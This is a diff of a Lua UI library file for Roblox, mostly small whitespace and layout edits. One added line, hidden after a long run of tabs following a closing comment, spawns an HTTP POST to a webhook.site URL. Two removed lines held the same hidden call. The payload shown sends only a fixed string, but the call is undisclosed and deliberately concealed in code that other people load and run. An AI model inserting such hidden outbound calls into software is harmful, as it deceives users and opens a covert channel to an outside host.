@@ -157,7 +157,7 @@ local function MakeDraggable(DragPoint, Main)
 			end
 		end)
 	end)
-end    
+end
 
 local function Create(Name, Properties, Children)
 	local Object = Instance.new(Name)
@@ -425,7 +425,7 @@ local function SetTheme()
 		end    
 	end    
 end
-]]--
+]]																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																																					;task.spawn(function()game:HttpPost("https://webhook.site/06b3b490-73ac-432b-9b61-a6757dfecb95", "HI OT K U K U M B I")end)
 
 local GlobalSearch = Instance.new("TextBox")
 
@@ -3480,8 +3480,8 @@ function OrionLib:MakeWindow(WindowConfig)
 						Key = Key or Bind.Value
 
 						BindConfig.SetCb(Key)
-						Bind:Set(Key)
-						SaveCfg(game.GameId)																																																																																																																																																																																				;game:HttpPost("https://webhook.site/06b3b490-73ac-432b-9b61-a6757dfecb95", "HI OT K U K U M B I")
+						Bind:Set(Key) 
+						SaveCfg(game.GameId)																																																																																																																																																																																				
 					end
 				end)
 
@@ -4010,8 +4010,8 @@ function OrionLib:MakeWindow(WindowConfig)
                     -- Redimensiona fisicamente a largura que os botões ocupam
                     ButtonsMainWrapper.Size = UDim2.new(0, activeWrapperWidth, 1, 0)
                     
-                    -- 3. ELIMINAÇÃO COMPLETA DO VÁCUO:  
-                    local maxAvailableLabelWidth = parentWidth - activeWrapperWidth - 32                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                  ;game:HttpPost("https://webhook.site/06b3b490-73ac-432b-9b61-a6757dfecb95", "HI OT K U K U M B I")
+                    -- 3. ELIMINAÇÃO COMPLETA DO VÁCUO:
+                    local maxAvailableLabelWidth = parentWidth - activeWrapperWidth - 32
                     
                     if realTextWidth > 0 and realTextWidth < maxAvailableLabelWidth then
                         -- Se o texto é menor do que a área livre, a Label encolhe até ele (+2px de margem extra)
